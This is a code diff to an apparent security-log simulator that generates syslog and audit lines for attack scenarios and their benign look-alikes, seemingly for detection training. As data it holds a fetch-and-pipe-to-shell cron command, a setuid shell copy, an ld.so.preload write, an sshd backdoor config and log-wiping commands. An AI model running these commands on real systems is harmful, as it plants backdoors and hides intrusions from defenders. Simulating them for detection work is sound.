@@ -101,6 +101,17 @@ _THREATS = [
     {"event": "wip_systemd_persistence", "weight": 6},
     {"event": "wip_faillock_lockout",  "weight": 6},
     {"event": "wip_privileged_container", "weight": 4},
+    {"event": "wip_cryptominer",       "weight": 5},
+    {"event": "wip_setuid_crash_loop", "weight": 3},
+    {"event": "wip_ptrace_attach",     "weight": 3},
+    {"event": "wip_suid_backdoor",     "weight": 5},
+    {"event": "wip_ld_preload",        "weight": 4},
+    {"event": "wip_root_password_su",  "weight": 5},
+    {"event": "wip_sshd_backdoor_config", "weight": 4},
+    {"event": "wip_internal_ssh_scan", "weight": 5},
+    {"event": "wip_internal_password_spray", "weight": 5},
+    {"event": "wip_log_clearing",      "weight": 5},
+    {"event": "wip_su_brute",          "weight": 6},
 ]
 
 
@@ -694,14 +705,16 @@ def _container_down(seq, cid, veth, port_no):
 _ROLE_COMMANDS = {
     "web": ["/usr/bin/systemctl status apache2", "/usr/sbin/apachectl configtest",
             "/usr/bin/systemctl reload apache2", "/usr/bin/tail -n 200 /var/log/apache2/error.log",
-            "/usr/bin/certbot certificates"],
+            "/usr/bin/certbot certificates", "/usr/bin/chown -R www-data:www-data /var/www/html/uploads"],
     "app": ["/usr/bin/systemctl restart orders-api.service", "/usr/bin/journalctl -u orders-api -n 100 --no-pager",
             "/usr/bin/docker ps", "/usr/bin/docker logs --tail 100 orders-api",
-            "/usr/bin/systemctl status inventory-worker.service"],
+            "/usr/bin/systemctl status inventory-worker.service",
+            "/usr/bin/chown -R deploy:deploy /opt/orders-api", "/usr/bin/chmod 640 /etc/orders-api/config.yaml"],
     "db": ["/usr/bin/systemctl status postgresql-16", "/usr/bin/du -sh /var/lib/pgsql/16/data",
            "/usr/bin/tail -n 100 /var/lib/pgsql/16/data/log/postgresql-Thu.log"],
     "ci": ["/usr/bin/systemctl status jenkins", "/usr/bin/journalctl -u jenkins -n 200 --no-pager",
-           "/usr/bin/df -h /var/lib/jenkins", "/usr/bin/systemctl restart jenkins"],
+           "/usr/bin/df -h /var/lib/jenkins", "/usr/bin/systemctl restart jenkins",
+           "/usr/bin/chown -R jenkins:jenkins /var/lib/jenkins/workspace"],
     "scm": ["/usr/bin/systemctl status bitbucket", "/usr/bin/df -h /var/atlassian",
             "/usr/bin/tail -n 200 /var/atlassian/application-data/bitbucket/log/atlassian-bitbucket.log"],
     "monitoring": ["/usr/bin/systemctl restart grafana-server", "/usr/bin/systemctl status prometheus",
@@ -710,7 +723,8 @@ _ROLE_COMMANDS = {
     "log": ["/usr/bin/systemctl status rsyslog", "/usr/bin/du -sh /var/log/remote",
             "/usr/bin/systemctl restart rsyslog", "/usr/bin/journalctl --disk-usage",
             "/usr/bin/journalctl --vacuum-size=2G"],
-    "sftp": ["/usr/bin/du -sh /srv/sftp", "/usr/bin/ls -la /srv/sftp/inbound"],
+    "sftp": ["/usr/bin/du -sh /srv/sftp", "/usr/bin/ls -la /srv/sftp/inbound",
+             "/usr/bin/chmod 750 /srv/sftp/inbound"],
 }
 _COMMON_COMMANDS = {
     "ubuntu": ["/usr/bin/apt update", "/usr/bin/apt list --upgradable", "/usr/bin/df -h",
@@ -810,6 +824,28 @@ def _admin_extra(seq, config, ctx, user, tty):
         _sudo(seq, user, "/usr/sbin/modprobe " + random.choice(("br_netfilter", "nf_conntrack")), tty=tty)
         seq.gap(0.1, 1)
         _sudo_end(seq)
+    elif roll < 0.165:
+        # Habit: try `su -`, which fails (root is locked on Ubuntu, and nobody carries the
+        # RHEL root password), then fall back to sudo -i. Twin of wip_su_brute.
+        tag = f"su[{_pid()}]"
+        seq.gap(8, 90)
+        _su_fail(seq, user, tty, tag=tag)
+        seq.gap(2, 10)
+        _sudo(seq, user, "/bin/bash", tty=tty)
+        seq.gap(30, 600)
+        _sudo_end(seq)
+    elif roll < 0.175 and host.get("role") in ("app", "ci"):
+        # The deploy service account allowed to run containers. usermod touches a local
+        # account only; once per host.
+        done = _USERMOD_DONE.setdefault(host["hostname"], set())
+        if "deploy" not in done:
+            done.add("deploy")
+            seq.gap(8, 90)
+            _sudo(seq, user, "/usr/sbin/usermod -aG docker deploy", tty=tty)
+            mpid = _pid()
+            seq.add(_AUTH, _INFO, f"usermod[{mpid}]", "add 'deploy' to group 'docker'")
+            seq.add(_AUTH, _INFO, f"usermod[{mpid}]", "add 'deploy' to shadow group 'docker'")
+            _sudo_end(seq)
     elif roll < 0.18 and _dept(config, ctx, user) == "IT":
         # A new admin added to the local admin group by IT (twin of wip_sudo_group_add).
         mates = [u for u in _linux_people(config, ctx)
@@ -833,6 +869,33 @@ def _admin_extra(seq, config, ctx, user, tty):
         seq.gap(20, 300)
         _container_down(seq, cid, veth, port_no)
         _sudo_end(seq)
+
+
+_USERMOD_DONE = {}
+
+
+def _su_fac(host):
+    return _AUTHPRIV if _rhel(host) else _AUTH
+
+
+def _su_fail(seq, user, tty, target="root", tag=None):
+    """A wrong password at `su`: pam_unix refuses the local target account, then su's own
+    FAILED SU line (util-linux). rhost is empty for a local su."""
+    tag = tag or f"su[{_pid()}]"
+    _pam_auth(seq, tag, "su-l", f"pts/{tty}", target, False, logname=user, uid=_uid(user), ruser=user)
+    seq.add(_su_fac(seq.host), _NOTICE, tag, f"FAILED SU (to {target}) {user} on pts/{tty}")
+    return tag
+
+
+def _su_ok(seq, user, tty, target="root", tag=None):
+    """`su -` with the target's own password (no sudo line): pam_unix names the person's
+    real UID as the opener, which `sudo su -` never does (it shows uid=0)."""
+    tag = tag or f"su[{_pid()}]"
+    seq.add(_su_fac(seq.host), _NOTICE, tag, f"(to {target}) {user} on pts/{tty}")
+    seq.add(_AUTHPRIV, _INFO, tag,
+            f"pam_unix(su-l:session): session opened for user {target}(uid={_uid(target)}) "
+            f"by {user}(uid={_uid(user)})")
+    return tag
 
 
 _ANSIBLE_MODULES = ("setup", "apt", "dnf", "copy", "template", "systemd", "file", "lineinfile", "stat",
@@ -1582,23 +1645,96 @@ def _b_grafana(config, ctx):
     return seq.lines()
 
 
+def _segfault(seq, comm, lib, size, error=None):
+    """The kernel's unhandled-SIGSEGV report (show_signal_msg): the segfault line
+    (Linux 6.8 adds the CPU on Ubuntu), then the faulting-instruction Code: dump."""
+    host = seq.host
+    base = 0x7f0000000000 + random.randint(0, 0xffffff) * 0x1000
+    ip = base + random.randint(0x1000, size - 0x1000)
+    sp = 0x7ffc00000000 + random.randint(0, 0xffffffff) & ~0xf
+    cpu = random.randint(0, 3)
+    tail = "" if _rhel(host) else f" likely on CPU {cpu} (core {cpu}, socket 0)"
+    _kernel(seq, _INFO, f"{comm}[{random.randint(2000, 90000)}]: segfault at {random.randint(0, 0xfff):x} "
+                        f"ip {ip:016x} sp {sp:016x} error {error or random.choice((4, 6))} "
+                        f"in {lib}[{base:x}+{size:x}]{tail}")
+    code = [f"{random.randint(0, 255):02x}" for _ in range(64)]
+    _kernel(seq, _INFO, "Code: " + " ".join(code[:42]) + f" <{code[42]}> " + " ".join(code[43:]))
+
+
 def _b_app_crash(config, ctx):
-    """An application process crashing on its own: the kernel's segfault report (Linux
-    6.8 adds the CPU), from Apache on a web server or a Node worker on an app server."""
+    """An application process crashing on its own: the kernel's segfault report, from
+    Apache on a web server or a Node worker on an app server."""
     hosts = _hosts_by_role(config, "web", "app")
     if not hosts:
         return _b_cron(config, ctx)
     host = random.choice(hosts)
     comm, lib, size = (("apache2", "libphp.so", 0x2c1000) if host.get("role") == "web"
                        else ("node", "node", 0x2a3e000))
-    base = 0x7f0000000000 + random.randint(0, 0xffffff) * 0x1000
-    ip = base + random.randint(0x1000, size - 0x1000)
-    sp = 0x7ffc00000000 + random.randint(0, 0xffffffff) & ~0xf
-    cpu = random.randint(0, 3)
-    tail = "" if _rhel(host) else f" likely on CPU {cpu} (core {cpu}, socket 0)"
     seq = _Seq(host)
-    _kernel(seq, _INFO, f"{comm}[{random.randint(2000, 90000)}]: segfault at {random.randint(0, 0xfff):x} "
-                        f"ip {ip:016x} sp {sp:016x} error {random.choice((4, 6))} in {lib}[{base:x}+{size:x}]{tail}")
+    _segfault(seq, comm, lib, size)
+    return seq.lines()
+
+
+_NEW_PARTNERS = ("umbrella_edi", "stark_xfer", "wayne_ftp", "cyberdyne_edi", "soylent_sftp",
+                 "tyrell_data", "hooli_xfer", "vandelay_imp")
+_PARTNERS_MADE = set()
+
+
+def _b_sftp_onboard(config, ctx):
+    """IT setting up a new partner's chrooted SFTP login: a local no-shell account in the
+    sftponly group, a password, and its upload directory. The benign twin of a local
+    account created through sudo (wip_user_backdoor) -- but no shell, no admin group, and
+    it is never used to open an interactive session. Each name once."""
+    hosts = _hosts_by_role(config, "sftp")
+    free = [n for n in _NEW_PARTNERS if n not in _PARTNERS_MADE]
+    people = [u for u in _linux_people(config, ctx) if _dept(config, ctx, u) == "IT"]
+    if not hosts or not free or not people:
+        return _b_cron(config, ctx)
+    name = random.choice(free)
+    _PARTNERS_MADE.add(name)
+    host, user = hosts[0], random.choice(people)
+    seq = _Seq(host)
+    tty = random.randint(0, 3)
+    uid, upid = _uid(name), _pid()
+    _sudo(seq, user, f"/usr/sbin/useradd -m -d /srv/sftp/{name} -s /usr/sbin/nologin -G sftponly {name}", tty=tty)
+    seq.add(_AUTH, _INFO, f"useradd[{upid}]", f"new group: name={name}, GID={uid}")
+    seq.add(_AUTH, _INFO, f"useradd[{upid}]",
+            f"new user: name={name}, UID={uid}, GID={uid}, home=/srv/sftp/{name}, "
+            f"shell=/usr/sbin/nologin, from=/dev/pts/{tty}")
+    seq.add(_AUTH, _INFO, f"useradd[{upid}]", f"add '{name}' to group 'sftponly'")
+    _sudo_end(seq)
+    seq.gap(5, 30)
+    _sudo(seq, user, f"/usr/bin/passwd {name}", tty=tty)
+    seq.gap(5, 20)
+    seq.add(_AUTHPRIV, _NOTICE, f"passwd[{_pid()}]", f"pam_unix(passwd:chauthtok): password changed for {name}")
+    _sudo_end(seq)
+    for cmd in (f"/usr/bin/mkdir /srv/sftp/{name}/inbound",
+                f"/usr/bin/chown {name}:sftponly /srv/sftp/{name}/inbound"):
+        seq.gap(3, 20)
+        _sudo(seq, user, cmd, tty=tty)
+        seq.gap(0.1, 0.5)
+        _sudo_end(seq)
+    return seq.lines()
+
+
+def _ptrace_notice(seq, target_cmd, agent_cmd):
+    """Yama (ptrace_scope 1, the Ubuntu default) refusing an attach to a process that is
+    not the caller's descendant (report_access): both command lines quoted."""
+    tpid, apid = random.randint(2000, 90000), random.randint(2000, 90000)
+    _kernel(seq, _NOTICE, f'ptrace attach of "{target_cmd}"[{tpid}] was attempted by "{agent_cmd}"[{apid}]')
+
+
+def _b_ptrace_debug(config, ctx):
+    """A developer attaching a debugger to a running service on an Ubuntu app server, which
+    Yama refuses. The benign twin of wip_ptrace_attach: the target is the app's own
+    process, and it is a known debugger, not a credential path."""
+    hosts = [h for h in _hosts_by_role(config, "app") if not _rhel(h)]
+    if not hosts:
+        return _b_cron(config, ctx)
+    seq = _Seq(random.choice(hosts))
+    target = random.choice(("node /opt/orders-api/server.js", "/usr/bin/python3 /opt/inventory/worker.py"))
+    agent = random.choice(("gdb", "py-spy dump --pid", "strace -p"))
+    _ptrace_notice(seq, target, agent)
     return seq.lines()
 
 
@@ -1645,6 +1781,8 @@ _BENIGN_MIX = [
     (_b_grafana, 4, False),
     (_b_app_crash, 0.3, False),
     (_b_svc_password, 0.4, True),
+    (_b_sftp_onboard, 0.15, True),
+    (_b_ptrace_debug, 0.2, True),
 ]
 # Generators that run only inside their schedule window.
 _WINDOWS = {_b_vuln_scan: _scan_window, _b_patch_reboot: _reboot_window}
@@ -2203,6 +2341,294 @@ def _t_privileged_container(config, ctx):
     return seq.lines()
 
 
+
+# ── Threats added 2026-12-05 (second set) ────────────────────────────────────────
+
+def _multi(seqs, lo, hi):
+    """Bursts on several hosts in order, the last one ending now."""
+    parts, ago = [], 0.0
+    for sq in reversed(seqs):
+        parts.append(sq.lines(end_ago=ago))
+        ago += sq.t + random.uniform(lo, hi)
+    out = []
+    for part in reversed(parts):
+        out += part
+    return out
+
+
+def _workstation_source(config, ctx):
+    """An employee computer's internal address (the foothold an inside actor works from),
+    the Bad User target's when focused."""
+    focused = focus_source_ip()
+    if focused:
+        return focused
+    for _ in range(5):
+        info = correlated_or_random_user(ctx, prob=0, preferred_device_type="workstation") if ctx else None
+        ip = (info or {}).get("ip")
+        if ip:
+            return ip
+    return mgmt_plane.admin_source(config)
+
+
+_MINER_COMMS = ("kdevtmpfsi", "kswapd0", "xmrig", "dbused", "sysupdate", "networkservice")
+
+
+def _t_cryptominer(config, ctx):
+    """A coin miner left behind on a server: a root cron job fetches a loader from the
+    internet and pipes it to a shell, and the miner (XMRig and its renamed copies) writes
+    the Intel prefetch MSR 0x1a4, which the kernel warns about by process name -- the
+    detail that survives a rename. Not tied to any person's session."""
+    hosts = _hosts_by_role(config, "app", "ci", "web", "scm") or _hosts(config)
+    seq = _Seq(random.choice(hosts))
+    c2 = rare_external_ip()
+    path = random.choice(("ldr.sh", "cr.sh", "x86_64", "init.sh"))
+    job = f"(curl -fsSL http://{c2}/{path}||wget -q -O- http://{c2}/{path})|sh"
+    _cron_run(seq, job)
+    seq.gap(5, 90)
+    comm = random.choice(_MINER_COMMS)
+    _kernel(seq, _WARNING, f"msr: Write to unrecognized MSR 0x1a4 by {comm} (pid: {random.randint(2000, 90000)}).")
+    _kernel(seq, _WARNING,
+            "msr: See https://git.kernel.org/pub/scm/linux/kernel/git/tip/tip.git/about for details.")
+    if random.random() < 0.5:                 # the cron job runs again the next minute
+        seq.gap(55, 65)
+        _cron_run(seq, job)
+    return seq.lines()
+
+
+_SETUID_TARGETS = (("sudoedit", "libc.so.6", 0x195000), ("pkexec", "libc.so.6", 0x195000),
+                   ("su", "libc.so.6", 0x195000), ("chsh", "libc.so.6", 0x195000))
+
+
+def _t_setuid_crash_loop(config, ctx):
+    """The same setuid program faulting over and over inside a minute -- what a local
+    privilege-escalation attempt against a setuid binary leaves in the log while it is
+    being tuned. error 4 is a read fault. Distinct from the one-off benign app crash."""
+    seq = _Seq(random.choice(_hosts(config)))
+    comm, lib, size = random.choice(_SETUID_TARGETS)
+    for _ in range(random.randint(4, 9)):
+        _segfault(seq, comm, lib, size, error=4)
+        seq.gap(0.3, 8)
+    return seq.lines()
+
+
+_PTRACE_TARGETS = ("/lib/systemd/systemd --user", "gnome-keyring-daemon --daemonize",
+                   "/usr/bin/ssh-agent", "sshd: %s [priv]")
+_PTRACE_AGENTS = ("gdb", "python3", "./x", "/tmp/.d/inj")
+
+
+def _t_ptrace_attach(config, ctx):
+    """An attach to another session's sensitive process (the keyring, ssh-agent, a privd
+    sshd) refused by Yama on Ubuntu. The benign twin attaches a known debugger to the
+    app's own process; here the target holds secrets and the tool is not a debugger."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx, where=lambda h: not _rhel(h))
+    seq.gap(10, 120)
+    target = random.choice(_PTRACE_TARGETS)
+    if "%s" in target:
+        target = target % user
+    _ptrace_notice(seq, target, random.choice(_PTRACE_AGENTS))
+    seq.gap(10, 120)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
+_SUID_STASH = ("/tmp/.sh", "/var/tmp/.bash", "/dev/shm/.x", "/usr/local/sbin/.cache")
+
+
+def _t_suid_backdoor(config, ctx):
+    """A copy of the shell made setuid-root through sudo (chmod 4755), so any user can run
+    it as root later. The benign twin is `chmod` fixing ownership on an app directory; the
+    tell here is the 4000 bit on a shell copy in a scratch path."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx)
+    stash = random.choice(_SUID_STASH)
+    seq.gap(20, 120)
+    _sudo(seq, user, f"/usr/bin/cp /bin/bash {stash}", tty=tty)
+    seq.gap(0.2, 2)
+    _sudo_end(seq)
+    seq.gap(2, 20)
+    _sudo(seq, user, f"/usr/bin/chmod 4755 {stash}", tty=tty)
+    _audit(seq, stash, "setuid", _uid(user), "chmod", "/usr/bin/chmod", ses=sid % 10000, syscall=268)
+    _sudo_end(seq)
+    seq.gap(10, 120)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
+def _t_ld_preload(config, ctx):
+    """A write to /etc/ld.so.preload through sudo: the loader then maps that library into
+    every dynamically linked program, the way a userland rootkit hides itself. Nothing
+    benign writes this file on these hosts."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx)
+    seq.gap(20, 120)
+    _sudo(seq, user, "/usr/bin/tee /etc/ld.so.preload", tty=tty)
+    _audit(seq, "/etc/ld.so.preload", "preload", _uid(user), "tee", "/usr/bin/tee",
+           ses=sid % 10000, nametype="CREATE")
+    _sudo_end(seq)
+    seq.gap(10, 120)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
+def _t_root_password_su(config, ctx):
+    """root's password reset through sudo (password changed for root), then `su -` into
+    root with that new password. The su opener is the person's own UID, not uid=0 as
+    `sudo su -` shows, and a root password change is itself unusual on these hosts."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx)
+    seq.gap(20, 120)
+    _sudo(seq, user, "/usr/bin/passwd root", tty=tty)
+    seq.gap(3, 15)
+    seq.add(_AUTHPRIV, _NOTICE, f"passwd[{_pid()}]", "pam_unix(passwd:chauthtok): password changed for root")
+    _sudo_end(seq)
+    seq.gap(5, 40)
+    tag = _su_ok(seq, user, tty, "root")
+    seq.gap(60, 1200)
+    seq.add(_AUTHPRIV, _INFO, tag, "pam_unix(su-l:session): session closed for user root")
+    seq.gap(5, 60)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
+def _t_sshd_backdoor_config(config, ctx):
+    """A drop-in sshd config that turns root login back on and opens a second port, the
+    daemon restarted, then a root password login. On RHEL, forgetting the SELinux port
+    label makes sshd fail to bind the new port (the give-away error)."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx)
+    host = seq.host
+    rhel = _rhel(host)
+    mpid = _stable("sshd-master:" + host["hostname"], 700, 1500)
+    seq.gap(20, 120)
+    _sudo(seq, user, "/usr/bin/tee /etc/ssh/sshd_config.d/99-maint.conf", tty=tty)
+    _audit(seq, "/etc/ssh/sshd_config.d/99-maint.conf", "sshd", _uid(user), "tee", "/usr/bin/tee",
+           ses=sid % 10000, nametype="CREATE")
+    _sudo_end(seq)
+    seq.gap(2, 20)
+    labelled = (not rhel) or random.random() < 0.5
+    if rhel and labelled:
+        _sudo(seq, user, "/usr/sbin/semanage port -a -t ssh_port_t -p tcp 2222", tty=tty)
+        seq.gap(0.5, 3)
+        _sudo_end(seq)
+    unit = "sshd" if rhel else "ssh"
+    _sudo(seq, user, f"/usr/bin/systemctl restart {unit}", tty=tty)
+    seq.gap(0.3, 2)
+    if rhel and not labelled:
+        seq.add(_sshd_fac(host), _ERR, f"sshd[{mpid}]",
+                "error: Bind to port 2222 on 0.0.0.0 failed: Permission denied.")
+        seq.add(_sshd_fac(host), _ERR, f"sshd[{mpid}]", "fatal: Cannot bind any address.")
+        _sudo_end(seq)
+        seq.gap(10, 120)
+        _ssh_close(seq, user, src, pid, port, sid)
+        return seq.lines()
+    seq.add(_sshd_fac(host), _INFO, f"sshd[{mpid}]", "Server listening on 0.0.0.0 port 2222.")
+    seq.add(_sshd_fac(host), _INFO, f"sshd[{mpid}]", "Server listening on :: port 2222.")
+    _sudo_end(seq)
+    seq.gap(10, 120)
+    _ssh_close(seq, user, src, pid, port, sid)
+    if random.random() < 0.7:
+        seq.gap(120, 1800)
+        src2 = _workstation_source(config, ctx)
+        rp, rport = _pid(), _port()
+        rsid = _ssh_open(seq, "root", src2, "password", rp, rport)
+        seq.gap(30, 600)
+        _ssh_close(seq, "root", src2, rp, rport, rsid)
+    return seq.lines()
+
+
+def _t_log_clearing(config, ctx):
+    """Covering tracks: journald vacuumed to nothing, the text auth log truncated, or
+    rsyslog's forwarding rule removed and the service restarted so nothing more reaches
+    the collector. journald's "Vacuuming done" is debug-level now, so the sudo line is the
+    only record of the vacuum."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx)
+    host = seq.host
+    choice = random.random()
+    seq.gap(20, 120)
+    if choice < 0.4:
+        _sudo(seq, user, "/usr/bin/journalctl --vacuum-time=1s", tty=tty)
+        seq.gap(0.5, 3)
+        _sudo_end(seq)
+    elif choice < 0.75:
+        logf = "/var/log/secure" if _rhel(host) else "/var/log/auth.log"
+        _sudo(seq, user, f"/usr/bin/truncate -s 0 {logf}", tty=tty)
+        _audit(seq, logf, "logtamper", _uid(user), "truncate", "/usr/bin/truncate", ses=sid % 10000)
+        _sudo_end(seq)
+    else:
+        _sudo(seq, user, r"/usr/bin/sed -i /@@/d /etc/rsyslog.conf", tty=tty)
+        _audit(seq, "/etc/rsyslog.conf", "logtamper", _uid(user), "sed", "/usr/bin/sed", ses=sid % 10000)
+        _sudo_end(seq)
+        seq.gap(2, 15)
+        _sudo(seq, user, "/usr/bin/systemctl restart rsyslog", tty=tty)
+        _systemd(seq, "Stopping " + _systemd_ident(host, "rsyslog.service", "System Logging Service") + "...")
+        _rsyslogd(seq, "exiting on signal 15.")
+        return seq.lines()                    # the forwarder is down; nothing after this ships
+    seq.gap(10, 120)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
+def _t_internal_ssh_scan(config, ctx):
+    """One inside workstation sweeping sshd across the server estate within seconds: each
+    server logs a bare connection from the same internal source, [preauth], no auth
+    attempt. Benign monitoring probes come from the monitoring host and hit one server."""
+    src = _workstation_source(config, ctx)
+    hosts = [h for h in _hosts(config) if h["ip"] != src] or _hosts(config)
+    picks = random.sample(hosts, k=min(len(hosts), random.randint(6, 12)))
+    seqs = []
+    for h in picks:
+        sq = _Seq(h)
+        fac = _sshd_fac(h)
+        pid, port = _pid(), _port()
+        if random.random() < 0.5:
+            sq.add(fac, _INFO, f"sshd[{pid}]", f"Connection closed by {src} port {port} [preauth]")
+        else:
+            sq.add(fac, _INFO, f"sshd[{pid}]",
+                   f"banner exchange: Connection from {src} port {port}: invalid format")
+        seqs.append(sq)
+    return _multi(seqs, 0.05, 1.5)
+
+
+def _t_internal_password_spray(config, ctx):
+    """One inside workstation trying a shared password against a handful of domain accounts
+    across several RHEL servers: pam_sss refuses each (one or two tries per account), and
+    the same source turns up on server after server. A lockout threat is many tries on one
+    account; this is few tries on many, fanned across hosts."""
+    src = _workstation_source(config, ctx)
+    hosts = [h for h in _hosts(config) if _rhel(h) and h["ip"] != src] or _hosts(config)
+    people = _linux_people(config, ctx) or ["it.admin"]
+    victims = random.sample(people, k=min(len(people), random.randint(3, 6)))
+    picks = random.sample(hosts, k=min(len(hosts), random.randint(3, 6)))
+    seqs = []
+    for h in picks:
+        sq = _Seq(h)
+        fac = _sshd_fac(h)
+        for v in random.sample(victims, k=min(len(victims), random.randint(2, 4))):
+            pid, port = _pid(), _port()
+            _pam_auth(sq, f"sshd[{pid}]", "sshd", "ssh", v, False, rhost=src)
+            sq.add(fac, _INFO, f"sshd[{pid}]",
+                   f"Failed keyboard-interactive/pam for {v} from {src} port {port} ssh2")
+            sq.add(fac, _INFO, f"sshd[{pid}]",
+                   f"Connection closed by authenticating user {v} {src} port {port} [preauth]")
+            sq.gap(1, 8)
+        seqs.append(sq)
+    return _multi(seqs, 2, 20)
+
+
+def _t_su_brute(config, ctx):
+    """Repeated `su` attempts in one session, each with a wrong password (FAILED SU),
+    sometimes landing in the end. The benign twin is a single failed `su -` before the
+    person falls back to sudo -i; here it is tried again and again."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx)
+    seq.gap(10, 60)
+    for _ in range(random.randint(3, 6)):
+        _su_fail(seq, user, tty, "root")
+        seq.gap(2, 8)
+    if random.random() < 0.4:
+        tag = _su_ok(seq, user, tty, "root")
+        seq.gap(30, 300)
+        seq.add(_AUTHPRIV, _INFO, tag, "pam_unix(su-l:session): session closed for user root")
+    seq.gap(5, 60)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
 _THREAT_FUNCS = {
     "wip_ssh_brute_force":   _t_ssh_brute_force,
     "wip_ssh_user_spray":    _t_ssh_user_spray,
@@ -2223,6 +2649,17 @@ _THREAT_FUNCS = {
     "wip_systemd_persistence": _t_systemd_persistence,
     "wip_faillock_lockout":  _t_faillock_lockout,
     "wip_privileged_container": _t_privileged_container,
+    "wip_cryptominer":       _t_cryptominer,
+    "wip_setuid_crash_loop": _t_setuid_crash_loop,
+    "wip_ptrace_attach":     _t_ptrace_attach,
+    "wip_suid_backdoor":     _t_suid_backdoor,
+    "wip_ld_preload":        _t_ld_preload,
+    "wip_root_password_su":  _t_root_password_su,
+    "wip_sshd_backdoor_config": _t_sshd_backdoor_config,
+    "wip_internal_ssh_scan": _t_internal_ssh_scan,
+    "wip_internal_password_spray": _t_internal_password_spray,
+    "wip_log_clearing":      _t_log_clearing,
+    "wip_su_brute":          _t_su_brute,
 }
 
 
